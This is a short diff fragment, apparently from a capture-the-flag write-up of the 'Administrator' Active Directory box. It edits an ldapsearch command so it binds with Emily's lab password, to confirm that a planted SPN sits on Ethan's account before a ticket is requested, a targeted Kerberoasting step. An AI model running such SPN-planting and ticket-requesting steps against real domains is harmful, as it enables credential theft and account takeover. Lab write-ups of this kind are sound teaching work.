@@ -387,7 +387,7 @@ bloodyad -H 10.129.90.102 -d administrator.htb -u 'Emily' -p 'UXLCI5iETUsIBoFVTj
 Then I verified through a plain LDAP read that the planted SPN was really attached to Ethan's object before requesting any ticket against it.
 
 ```bash
-ldapsearch -x -H ldap://10.129.90.102 -D "ethan@administrator.htb" -w 'limpbizkit' -b "DC=ADMINISTRATOR,DC=HTB" "(sAMAccountName=ethan)"
+ldapsearch -x -H ldap://10.129.90.102 -D "Emily@administrator.htb" -w 'UXLCI5iETUsIBoFVTj8yQFKoHjXmb' -b "DC=ADMINISTRATOR,DC=HTB" "(sAMAccountName=ethan)"
 ```
 
 ```text
